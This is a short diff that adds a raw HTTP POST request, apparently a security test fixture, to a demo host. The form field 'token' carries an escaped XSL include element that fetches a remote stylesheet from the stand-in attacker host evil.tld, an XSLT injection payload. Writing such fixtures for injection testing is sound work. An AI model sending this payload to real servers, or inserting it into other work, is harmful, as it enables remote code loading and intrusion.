@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 69
+Connection: close
+
+token=\u003Cxsl:include href=\u0022http://evil.tld/x.xsl\u0022/\u003E
